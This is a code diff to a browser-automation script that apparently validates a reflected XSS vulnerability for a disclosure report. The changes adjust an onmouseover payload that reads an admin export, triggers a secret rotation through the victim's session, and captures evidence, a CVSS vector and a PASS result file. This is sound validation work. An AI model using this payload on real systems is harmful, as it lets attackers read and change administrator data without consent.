@@ -27,14 +27,13 @@ const instances = [
 
 function payloadFor(instance) {
   return [
-    'x onmouseover=',
-    `document.getElementById('execution').textContent='XSS_EXECUTED_${instance.id}';`,
+    'x ',
+    `onmouseover=document.getElementById('execution').textContent='XSS_EXECUTED_${instance.id}';`,
     "setTimeout(()=>fetch('/admin/export').then(r=>r.text()).then(t=>{",
     "document.getElementById('leak').textContent=t;",
-    "return fetch('/admin/rotate',{method:'POST'})",
-    "}).then(()=>fetch('/admin/export')).then(r=>r.text()).then(t=>{",
-    "document.getElementById('after').textContent=t;document.body.dataset.done='1'",
-    '}),1200)',
+    "return(fetch('/admin/rotate',{method:'POST'}))",
+    "}).then(()=>fetch('/admin/export')).then(r=>r.text()).then(t=>",
+    "document.getElementById('after').textContent=t),600)",
   ].join('');
 }
 
@@ -92,7 +91,7 @@ async function validateInstance(browser, instance) {
   await admin.goto(quotedUrl, { waitUntil: 'networkidle' });
   const quotedAttributes = await admin.locator('#target').evaluate((element) =>
     Object.fromEntries([...element.attributes].map((attribute) => [attribute.name, attribute.value])));
-  await sleep(1800);
+  await sleep(1200);
   const quotedState = await (await admin.request.get(`${origin}/state`)).json();
   const quotedExecution = await admin.textContent('#execution');
   const quotedLeak = await admin.textContent('#leak');
@@ -101,7 +100,11 @@ async function validateInstance(browser, instance) {
   await admin.goto(craftedUrl, { waitUntil: 'domcontentloaded' });
   const unsafeAttributes = await admin.locator('#target').evaluate((element) =>
     Object.fromEntries([...element.attributes].map((attribute) => [attribute.name, attribute.value])));
-  await admin.hover('#target');
+  const unsafeOuterHtml = await admin.locator('#target').evaluate((element) => element.outerHTML);
+  console.log(JSON.stringify({ instance: instance.id, unsafeAttributes, unsafeOuterHtml }));
+  await admin.locator('#target').scrollIntoViewIfNeeded();
+  await admin.mouse.move(1, 1);
+  await admin.locator('#target').hover({ force: true });
   await admin.waitForFunction(
     (id) => document.getElementById('execution')?.textContent === `XSS_EXECUTED_${id}`,
     instance.id,
@@ -109,7 +112,7 @@ async function validateInstance(browser, instance) {
   );
   await admin.screenshot({ path: path.join(evidenceDir, `${instance.id}-02-exploit.png`), fullPage: true });
   await admin.waitForFunction(
-    (expected) => document.getElementById('after')?.textContent === expected && document.body.dataset.done === '1',
+    (expected) => document.getElementById('after')?.textContent === expected,
     instance.rotatedSecret,
     { timeout: 15000 },
   );
@@ -140,7 +143,7 @@ async function validateInstance(browser, instance) {
   };
 
   if (Object.values(assertions).includes(false)) {
-    throw new Error(`${instance.id} assertion failure: ${JSON.stringify({ assertions, anonymousExport, anonymousRotate, quotedAttributes, quotedState, quotedExecution, unsafeAttributes, execution, beforeExport, afterExport, state, cookies })}`);
+    throw new Error(`${instance.id} assertion failure: ${JSON.stringify({ assertions, anonymousExport, anonymousRotate, quotedAttributes, quotedState, quotedExecution, unsafeAttributes, unsafeOuterHtml, execution, beforeExport, afterExport, state, cookies })}`);
   }
 
   return {
@@ -151,6 +154,7 @@ async function validateInstance(browser, instance) {
     anonymousControls: { export: anonymousExport, rotate: anonymousRotate },
     quotedControl: { url: quotedUrl, attributes: quotedAttributes, state: quotedState, execution: quotedExecution, leak: quotedLeak, after: quotedAfter },
     unsafeAttributes,
+    unsafeOuterHtml,
     execution,
     beforeExport,
     afterExport,
@@ -231,7 +235,7 @@ async function validateInstance(browser, instance) {
       isolation,
       cvssCandidate: {
         vector: 'CVSS:3.1/AV:N/AC:L/PR:N/UI:R/S:C/C:H/I:H/A:N',
-        rationale: 'The URL-crafting attacker requires no target-application account; the administrator must open the crafted top-level URL.',
+        rationale: 'The URL-crafting attacker requires no target-application account; the administrator must open the crafted top-level URL and interact with its document action.',
       },
       claimBoundary: {
         established: [
@@ -253,7 +257,7 @@ async function validateInstance(browser, instance) {
     fs.writeFileSync(path.join(evidenceDir, 'RESULT.txt'), [
       'PRN_REFLECTED_GATE=PASS',
       'ATTACKER_APPLICATION_PRIVILEGES=NONE',
-      'ADMINISTRATOR_INTERACTION=CRAFTED_TOP_LEVEL_URL',
+      'ADMINISTRATOR_INTERACTION=CRAFTED_TOP_LEVEL_URL_AND_DOCUMENT_HOVER',
       'VICTIM_HOVER_EXECUTION=PASS',
       'QUOTED_CONTROL=PASS',
       'PROTECTED_READ_WRITE=PASS',
